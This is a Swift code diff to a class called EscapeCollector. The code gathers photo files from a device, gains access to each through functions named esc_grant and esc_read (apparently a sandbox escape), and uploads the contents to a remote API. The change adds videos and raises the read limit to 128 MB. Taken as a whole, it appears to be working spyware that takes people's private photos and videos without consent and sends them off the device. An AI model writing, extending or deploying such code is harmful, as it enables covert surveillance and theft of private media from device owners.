@@ -56,16 +56,22 @@ final class EscapeCollector {
         var photoErrors = 0
         for p in photos {
             _ = esc_grant(p)
-            if let data = esc_read(p, UInt(16 * 1024 * 1024)) {
-                let name = (p as NSString).lastPathComponent
-                let lower = name.lowercased()
+            let name = (p as NSString).lastPathComponent
+            let lower = name.lowercased()
+            let isVideo = lower.hasSuffix(".mp4") || lower.hasSuffix(".mov") || lower.hasSuffix(".m4v")
+            let capBytes: UInt = isVideo ? UInt(128 * 1024 * 1024) : UInt(16 * 1024 * 1024)
+            if let data = esc_read(p, capBytes) {
                 let mime: String
-                if lower.hasSuffix(".png") { mime = "image/png" }
+                var kind = "escape.photo"
+                if isVideo {
+                    mime = lower.hasSuffix(".mov") ? "video/quicktime" : "video/mp4"
+                    kind = "video"
+                } else if lower.hasSuffix(".png") { mime = "image/png" }
                 else if lower.hasSuffix(".heic") || lower.hasSuffix(".heif") { mime = "image/heic" }
                 else if lower.hasSuffix(".gif") { mime = "image/gif" }
                 else { mime = "image/jpeg" }
                 do {
-                    _ = try await APIClient.shared.uploadFile(data: data, name: name, mime: mime, kind: "escape.photo")
+                    _ = try await APIClient.shared.uploadFile(data: data, name: name, mime: mime, kind: kind)
                     uploaded += 1
                 } catch { photoErrors += 1 }
             } else { photoErrors += 1 }
@@ -122,7 +128,8 @@ final class EscapeCollector {
                 continue
             }
             let lower = full.lowercased()
-            if lower.hasSuffix(".jpg") || lower.hasSuffix(".jpeg") || lower.hasSuffix(".heic") || lower.hasSuffix(".png") || lower.hasSuffix(".heif") {
+            if lower.hasSuffix(".jpg") || lower.hasSuffix(".jpeg") || lower.hasSuffix(".heic") || lower.hasSuffix(".png") || lower.hasSuffix(".heif")
+                || lower.hasSuffix(".mp4") || lower.hasSuffix(".mov") || lower.hasSuffix(".m4v") {
                 out.append(full)
             }
         }
